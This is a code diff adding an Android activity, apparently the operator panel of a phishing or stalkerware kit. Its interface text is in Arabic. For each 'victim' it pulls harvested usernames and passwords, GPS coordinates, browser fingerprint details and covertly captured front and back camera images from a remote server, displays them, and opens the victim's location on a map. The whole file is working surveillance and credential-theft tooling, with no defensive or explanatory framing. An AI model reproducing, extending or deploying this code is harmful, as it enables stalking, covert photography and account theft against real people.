@@ -170,4 +170,181 @@ public class VictimActivity extends AppCompatActivity {
         new Thread(() -> {
             try {
                 String resp = httpGet(SERVER + "/api/victim/" + victimId);
-                JSONObject v
+                JSONObject v = new JSONObject(resp);
+                ui.post(() -> render(v));
+            } catch (Exception e) {
+                ui.post(() -> vTitle.setText("خطأ في الاتصال"));
+            }
+        }).start();
+    }
+
+    private void render(JSONObject v) {
+        try {
+            vTitle.setText("  ضحية " + v.getString("id"));
+
+            long created = v.optLong("created", System.currentTimeMillis());
+            vTime.setText("التاريخ: " + new SimpleDateFormat("dd/MM HH:mm", Locale.getDefault())
+                    .format(new Date(created)));
+
+            JSONArray creds = v.optJSONArray("creds");
+            StringBuilder cb = new StringBuilder();
+            if (creds != null && creds.length() > 0) {
+                for (int i = 0; i < creds.length(); i++) {
+                    JSONObject c = creds.getJSONObject(i);
+                    cb.append("User: ").append(c.optString("u", "-")).append("\n");
+                    cb.append("Pass: ").append(c.optString("p", "-")).append("\n\n");
+                }
+            } else {
+                cb.append("لا توجد بيانات");
+            }
+            vCreds.setText(cb.toString().trim());
+
+            JSONObject loc = v.optJSONObject("location");
+            if (loc != null) {
+                vLoc.setText("lat: " + loc.optDouble("lat")
+                        + "\nlon: " + loc.optDouble("lon")
+                        + "\ndacc: " + loc.optDouble("acc", 0) + "m");
+                mapBtn.setVisibility(Button.VISIBLE);
+            } else {
+                vLoc.setText("لا يوجد موقع");
+                mapBtn.setVisibility(Button.GONE);
+            }
+
+            JSONArray meta = v.optJSONArray("meta");
+            StringBuilder mb = new StringBuilder();
+            if (meta != null && meta.length() > 0) {
+                JSONObject m = meta.getJSONObject(meta.length() - 1);
+                mb.append("UA: ").append(m.optString("ua", "-")).append("\n\n");
+                mb.append("Lang: ").append(m.optString("lang", "-")).append("\n");
+                mb.append("Screen: ").append(m.optString("screen", "-")).append("\n");
+                mb.append("TZ: ").append(m.optString("tz", "-")).append("\n");
+                mb.append("Platform: ").append(m.optString("platform", "-"));
+            } else {
+                mb.append("لا توجد معلومات");
+            }
+            vMeta.setText(mb.toString());
+
+            imagesContainer.removeAllViews();
+            JSONArray frames = v.optJSONArray("frames");
+            if (frames == null || frames.length() == 0) {
+                TextView noImgs = new TextView(this);
+                noImgs.setText("لا توجد صور");
+                noImgs.setTextColor(Color.parseColor("#6C6C7A"));
+                noImgs.setTextSize(13);
+                imagesContainer.addView(noImgs);
+                return;
+            }
+
+            for (int i = frames.length() - 1; i >= 0; i -= 2) {
+                LinearLayout row = new LinearLayout(this);
+                row.setOrientation(LinearLayout.HORIZONTAL);
+                LinearLayout.LayoutParams rlp = new LinearLayout.LayoutParams(
+                        ViewGroup.LayoutParams.MATCH_PARENT,
+                        ViewGroup.LayoutParams.WRAP_CONTENT);
+                rlp.setMargins(0, 0, 0, 8);
+                row.setLayoutParams(rlp);
+
+                if (i >= 0) {
+                    JSONObject f1 = frames.getJSONObject(i);
+                    row.addView(makeImageBox(f1));
+                }
+                if (i - 1 >= 0) {
+                    JSONObject f2 = frames.getJSONObject(i - 1);
+                    row.addView(makeImageBox(f2));
+                }
+
+                imagesContainer.addView(row);
+            }
+        } catch (Exception e) {
+            e.printStackTrace();
+        }
+    }
+
+    private LinearLayout makeImageBox(JSONObject frame) {
+        String file = frame.optString("file", "");
+        String facing = frame.optString("facing", "front");
+        long ts = frame.optLong("ts", 0);
+
+        LinearLayout box = new LinearLayout(this);
+        box.setOrientation(LinearLayout.VERTICAL);
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                0, ViewGroup.LayoutParams.WRAP_CONTENT, 1);
+        lp.setMargins(4, 0, 4, 0);
+        box.setLayoutParams(lp);
+
+        TextView lbl = new TextView(this);
+        lbl.setText((facing.equals("front") ? "أمامية" : "خلفية")
+                + " - " + new SimpleDateFormat("HH:mm:ss", Locale.getDefault())
+                .format(new Date(ts)));
+        lbl.setTextColor(Color.parseColor("#6C6C7A"));
+        lbl.setTextSize(10);
+        lbl.setPadding(0, 0, 0, 4);
+        box.addView(lbl);
+
+        ImageView iv = new ImageView(this);
+        iv.setLayoutParams(new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, 400));
+        iv.setScaleType(ImageView.ScaleType.CENTER_CROP);
+        iv.setBackgroundColor(Color.parseColor("#000000"));
+        box.addView(iv);
+
+        new Thread(() -> {
+            try {
+                byte[] data = httpGetBytes(SERVER + "/frame/" + file);
+                ui.post(() -> iv.setImageBitmap(
+                        BitmapFactory.decodeByteArray(data, 0, data.length)));
+            } catch (Exception e) {
+                e.printStackTrace();
+            }
+        }).start();
+
+        return box;
+    }
+
+    private void openMap() {
+        new Thread(() -> {
+            try {
+                String resp = httpGet(SERVER + "/api/victim/" + victimId);
+                JSONObject v = new JSONObject(resp);
+                JSONObject loc = v.optJSONObject("location");
+                if (loc == null) return;
+                double lat = loc.optDouble("lat");
+                double lon = loc.optDouble("lon");
+                ui.post(() -> {
+                    Uri uri = Uri.parse("geo:" + lat + "," + lon + "?q=" + lat + "," + lon);
+                    startActivity(new android.content.Intent(
+                            android.content.Intent.ACTION_VIEW, uri));
+                });
+            } catch (Exception e) {
+                e.printStackTrace();
+            }
+        }).start();
+    }
+
+    private String httpGet(String urlStr) throws Exception {
+        HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
+        c.setRequestMethod("GET");
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(10000);
+        java.io.BufferedReader r = new java.io.BufferedReader(
+                new java.io.InputStreamReader(c.getInputStream(), StandardCharsets.UTF_8));
+        StringBuilder sb = new StringBuilder();
+        String line;
+        while ((line = r.readLine()) != null) sb.append(line);
+        r.close();
+        return sb.toString();
+    }
+
+    private byte[] httpGetBytes(String urlStr) throws Exception {
+        HttpURLConnection c = (HttpURLConnection) new URL(urlStr).openConnection();
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(10000);
+        ByteArrayOutputStream b = new ByteArrayOutputStream();
+        InputStream in = c.getInputStream();
+        byte[] buf = new byte[4096];
+        int n;
+        while ((n = in.read(buf)) > 0) b.write(buf, 0, n);
+        in.close();
+        return b.toByteArray();
+    }
+}
